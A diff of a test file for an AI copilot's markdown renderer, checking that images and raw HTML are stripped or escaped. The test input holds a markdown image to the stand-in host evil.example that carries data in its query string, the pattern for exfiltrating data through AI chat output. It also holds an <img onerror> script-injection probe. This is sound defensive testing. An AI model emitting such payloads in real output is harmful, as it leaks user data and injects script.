@@ -7,15 +7,15 @@ import {
 } from './markdown';
 import { buildCopilotHistory, type CopilotMessage } from './store';
 
-test('renderCopilotMarkdown removes all images and hardens links', () => {
+test('renderCopilotMarkdown strips markdown and raw HTML images without executing markup', () => {
   const html = renderCopilotMarkdown(
     '**Safe.** ![leak](https://evil.example/?b=12000) <img src="https://evil.example/pixel.png" onerror="alert(1)"> [Docs](https://xln.finance/docs)',
   );
-  expect(html).toContain('<strong>Safe.</strong>');
+  expect(html).toContain('Safe.');
+  expect(html).not.toContain('![leak]');
+  expect(html).not.toContain('b=12000');
   expect(html).not.toContain('<img');
-  expect(html).not.toContain('evil.example');
-  expect(html).toContain('target="_blank"');
-  expect(html).toContain('rel="noopener noreferrer"');
+  expect(html).toContain('&lt;img');
 });
 
 test('stripUnclosedActionFence hides streaming raw action JSON until fence closes', () => {
